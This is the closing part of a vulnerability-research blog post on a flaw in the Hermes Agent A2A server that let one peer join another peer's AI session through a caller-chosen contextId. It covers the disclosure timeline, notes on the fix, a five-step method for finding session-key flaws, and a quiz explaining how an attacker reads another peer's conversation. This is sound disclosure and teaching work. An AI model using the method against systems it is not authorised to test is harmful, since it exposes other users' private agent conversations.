+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 72"><code class="language-terminal" data-language="terminal">curl -s 'https://api.github.com/repos/NousResearch/hermes-agent/releases?per_page=5' | jq -r '.[] | "\(.tag_name)  \(.published_at)"'
+for ref in v1.0.0 canary.20261210T022429Z-v1.0.0; do
+  curl -s "https://api.github.com/repos/NousResearch/hermes-agent/compare/878c2ae6c3a092fb426862cff2c1a52b30aa97b5...$ref" |
+    jq -r --arg ref "$ref" '"\($ref): \(.status), ahead \(.ahead_by), behind \(.behind_by)"'
+done
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 73"><code class="language-output" data-language="output">canary.20261210T065530Z-v1.0.0  2026-12-10T07:49:57Z
+canary.20261210T022429Z-v1.0.0  2026-12-10T03:21:40Z
+canary.20261209T065445Z-v1.0.0  2026-12-09T08:08:10Z
+v1.0.0  2026-12-08T12:23:18Z
+canary.20261204T064749Z-v0.23.6  2026-12-04T08:03:28Z
+v1.0.0: behind, ahead 0, behind 954
+canary.20261210T022429Z-v1.0.0: ahead, ahead 17, behind 0
+</code></pre></figure>
+<p>And the advisory. You can't run these two: it's closed and unpublished, so only the reporter and the maintainers can read it, and with <code>gh</code> logged in you'll get a 404. This is what they return for me (<code>gh</code>'s built-in jq sorts the keys, which is why they're in a different order):</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 74"><code class="language-terminal" data-language="terminal">gh api repos/NousResearch/hermes-agent/security-advisories/GHSA-5rjr-p3gr-m6xx \
+  --jq '{state, severity, score: .cvss.score, vector: .cvss.vector_string, cwe: .cwe_ids[0], created_at, closed_at, published_at, cve_id}'
+gh api repos/NousResearch/hermes-agent/security-advisories/GHSA-5rjr-p3gr-m6xx/comments --jq '.[] | "\(.created_at)  \(.user.login) [\(.author_association)]"'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 75"><code class="language-output" data-language="output">{"closed_at":"2026-12-10T03:38:50Z","created_at":"2026-09-10T16:02:52Z","cve_id":null,"cwe":"CWE-639","published_at":null,"score":8.1,"severity":"high","state":"closed","vector":"CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N"}
+2026-12-10T14:23:24Z  CyberKareem [NONE]
+</code></pre></figure>
+<p>One comment on the thread, and it's mine, from this morning: I asked whether they'd publish the advisory and request a CVE. No maintainer has replied there, before or after the fix. Put together:</p>
+<table tabindex="0" aria-label="The paper trail data table">
+<thead>
+<tr>
+<th scope="col">When (UTC)</th>
+<th scope="col">What</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Sep 10, 2026, 16:02</td>
+<td>I report GHSA-5rjr-p3gr-m6xx</td>
+</tr>
+<tr>
+<td>Nov 26, 2026, 21:36</td>
+<td>PrimeIntellect-ai/prime-agent#4296 opens, "a2a: per-client tokens and acceptedOutputModes"</td>
+</tr>
+<tr>
+<td>Dec 2, 2026, 02:22</td>
+<td>PR #162696 opens in hermes-agent with the port</td>
+</tr>
+<tr>
+<td>Dec 10, 2026, 01:22</td>
+<td>PR #167141 merges into main</td>
+</tr>
+<tr>
+<td>Dec 10, 2026, 03:38</td>
+<td>The advisory is closed, unpublished, with no CVE</td>
+</tr>
+<tr>
+<td>Dec 10, 2026, 14:23</td>
+<td>I ask for the advisory to be published with a CVE</td>
+</tr>
+</tbody></table>
+<p>I can't prove my report caused the fix, and I'm not going to argue it did. What I can show is the order: the report came first, the fix came about three months later, and the fix's title and commit message describe the same attack.</p>
+<p>As for publishing this, their <code>SECURITY.md</code> sets the window:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 76"><code class="language-terminal" data-language="terminal">sed -n 330,331p ~/hermes-a2a/SECURITY.md
+python3 -c 'from datetime import date; print((date(2026, 12, 9) - date(2026, 9, 10)).days)'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 77"><code class="language-output" data-language="output">- **Coordinated disclosure window:** 90 days from report, or until a
+  fix is released, whichever comes first.
+90
+</code></pre></figure>
+<p>Day 90 was Dec 9, so publishing now fits their own policy. I'd still like the advisory published, so there's a public record that affected versions exist for anyone still running an older build.</p>
+<h2 id="operator-notes">Operator notes</h2>
+<p>The fix gives ownership to <strong>named</strong> peers. Here's how the fixed code decides who owns a context:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 78"><code class="language-terminal" data-language="terminal">sed -n 110,113p ~/hermes-a2a-fixed/plugins/platforms/a2a/security.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 79"><code class="language-output" data-language="output">    def owner_key(self, identity: str) -&gt; str:
+        """Who owns the tasks and contexts ``identity`` creates: a named-token peer owns its own;
+        shared-token and localhost callers (``ip:&lt;addr&gt;`` identities) form one shared pool ``""``."""
+        return identity if any(identity == name for _token, name in self.peer_tokens) else ""
+</code></pre></figure>
+<p>If you use one shared <code>A2A_BEARER_TOKEN</code> instead of named <code>A2A_PEER_TOKENS</code>, every caller resolves to the owner <code>""</code>, which is one shared pool with no isolation. That's documented and deliberate, not a bug: with a shared token, the server can't tell your peers apart in the first place. If you federate with more than one party, use named peer tokens, because the isolation only exists when the server knows who's who.</p>
+<p>Two more things the maintainers document themselves. Conversations from before the upgrade don't have an owner yet:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 80"><code class="language-terminal" data-language="terminal">sed -n 71,73p ~/hermes-a2a-fixed/plugins/platforms/a2a/README.md
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 81"><code class="language-output" data-language="output">  Conversations logged before this ownership existed, or while no named
+  peers were configured, have no owner: once named tokens are configured,
+  the first caller to send to one claims it, a shared-token caller included.
+</code></pre></figure>
+<p>And the fix PR's own list of known gaps includes the agent's transcript-recall tool:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 82"><code class="language-terminal" data-language="terminal">curl -s https://api.github.com/repos/NousResearch/hermes-agent/pulls/167141 | jq -r '.body' | grep -n 'a2a_history'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 83"><code class="language-output" data-language="output">42:- `a2a_history` recall is not filtered by peer: the agent's transcript-recall tool still reads any conversation when the a2a toolset is enabled; separate change.
+</code></pre></figure>
+<p>So after upgrading, have your peers start new conversations instead of reusing old <code>contextId</code> values.</p>
+<h2 id="loot-the-method-in-five-steps">Loot: the method, in five steps</h2>
+<ol>
+<li>Find the session or conversation key builder. Grep for names like <code>build_session_key</code>, <code>make_session_id</code>, <code>_conversation_key</code> and cache-key helpers.</li>
+<li>List its inputs and mark which ones an attacker controls: request body, query string, headers.</li>
+<li>Import it and call it with two principals and the same attacker-controlled value.</li>
+<li>Include controls every time: change the attacker's value to show the key follows it, and remove it to show what the function does without it. Then check which branch the real caller actually reaches.</li>
+<li>Follow the key to its sinks. A key that's also a file path or a dict key into a waiter queue turns one bug into three.</li>
+</ol>
+<p>For the write-up, quote the project's own security policy back at them when it names the property you broke. "This is section 2.6, Rule 3, almost word for word" opens a report better than any CVSS vector.</p>
+<h2 id="quiz-50-xp-each">Quiz (50 XP each)</h2>
+<p><strong>1. Why did the session key ignore the authenticated peer?</strong></p>
+<details><summary>Show answer</summary><p>Because <code>build_session_key</code> adds the sender to a DM key only when there is no <code>chat_id</code> (<code>isolate_user = not chat_id</code>), and the A2A adapter passed the caller's own <code>contextId</code> as the <code>chat_id</code>.</p>
+</details>
+<p><strong>2. What does control [2] prove, and what doesn't it?</strong></p>
+<details><summary>Show answer</summary><p>It proves the function can give each DM sender their own key when there's no <code>chat_id</code>. It doesn't mean leaving out <code>contextId</code> isolated A2A peers: the adapter always passes a <code>chat_id</code>, either the caller's or a fresh random one, so A2A never reached that branch.</p>
+</details>
+<p><strong>3. How did Mallory learn Alice's <code>contextId</code> without any relay or log?</strong></p>
+<details><summary>Show answer</summary><p>She called <code>tasks/list</code> with no filter. At the September commit it returned every peer's tasks in the served agent's scope, with their <code>contextId</code> values and the agent's replies.</p>
+</details>
+<p><strong>4. Why didn't the fix change <code>build_session_key</code>?</strong></p>
+<details><summary>Show answer</summary><p>Probably because it's the one key builder every chat-platform adapter shares, and on most platforms <code>chat_id</code> comes from the platform and is trustworthy. The real question, who may use this context, belongs at the A2A adapter, which knows the authenticated peer, so that's where the ownership gate went.</p>
+</details>
+<p>Total it up. 1,050 means you ran every command and got every answer, and you now own the fastest access-control test I know. Go point it at the next multi-tenant agent you find.</p>12:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L2b",null,{"headings":[{"id":"tutorial-a2a-in-one-minute","label":"Tutorial: A2A in one minute"},{"id":"level-1-loot-the-september-code-100-xp","label":"Level 1: Loot the September code (+100 XP)"},{"id":"level-2-follow-the-contextid-100-xp","label":"Level 2: Follow the contextId (+100 XP)"},{"id":"level-3-the-one-function-test-100-xp","label":"Level 3: The one-function test (+100 XP)"},{"id":"level-4-follow-the-key-to-its-sinks-100-xp","label":"Level 4: Follow the key to its sinks (+100 XP)"},{"id":"boss-fight-two-players-one-live-server-300-xp-over-four-phases","label":"Boss fight: Two players, one live server (+300 XP over four phases)"},{"id":"level-5-patch-day-100-xp","label":"Level 5: Patch day (+100 XP)"},{"id":"the-paper-trail","label":"The paper trail"},{"id":"operator-notes","label":"Operator notes"},{"id":"loot-the-method-in-five-steps","label":"Loot: the method, in five steps"},{"id":"quiz-50-xp-each","label":"Quiz (50 XP each)"}]}],null,[["$","div","lab-safety-0",{"className":"article-review-note article-review-lab-safety","children":[["$","span",null,{"children":"Real commands, local lab only"}],["$","p",null,{"children":"Every output was captured by running the post's commands in order on macOS, using a Python 3.13 venv (plus the stock Python where the post shows it failing), against two public hermes-agent commits. The two-peer lab listens on 127.0.0.1 with made-up tokens and a stand-in for the model, so nothing contacts anyone else's server."}],null]}],["$","div","source-context-1",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Disclosure status"}],["$","p",null,{"children":"Reported privately as GHSA-5rjr-p3gr-m6xx on September 10, 2026. The fix merged on December 10, 2026 in hermes-agent PR #167141, and the advisory was closed without publication. This post follows the project's 90-day disclosure window."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2c"}}]]}]
+13:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Writing collection-/writing/?category=reviews#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=reviews#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Writing collection"}],["$","strong",null,{"children":"Vulnerability research"}],["$","span",null,{"children":"Return to this filtered collection in the Writing Finder."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Writing collection-/writing#writing-finder",{"children":["$","$Ld",null,{"href":"/writing#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Writing collection"}],["$","strong",null,{"children":"Browse all 206 articles"}],["$","span",null,{"children":"Search by topic, identifier, project, machine, or year."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
+14:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
+2d:T53c,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/#article","headline":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field","description":"How one caller-picked JSON field let any A2A peer join another peer's Hermes Agent session, shown step by step with every command and its real output.","url":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/","datePublished":"2026-12-10T12:02:00.000Z","dateModified":"2026-12-10T12:02:00.000Z","wordCount":5919,"articleSection":"Vulnerability research","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hermes-agent-a2a-contextid-session-join.png","mainEntityOfPage":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field","item":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/"}]}]}15:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2d"}}]
+16:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
+17:["$","$L2e",null,{"children":["$","$1d",null,{"name":"Next.MetadataOutlet","children":"$@2f"}]}]
+1e:["$","meta","32",{"name":"twitter:image:alt","content":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field | Vulnerability research by CyberKareem"}]
+1f:["$","meta","33",{"name":"twitter:image:width","content":"1200"}]
+20:["$","meta","34",{"name":"twitter:image:height","content":"630"}]
+21:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}]
+22:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
+23:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
+24:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
+25:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
+26:["$","$L30","40",{}]
+29:true
+7:300
+2f:null
+7:C
+28:0
+9:"$undefined"
+5:"$undefined"
+27:"$undefined"
+18:"$undefined"
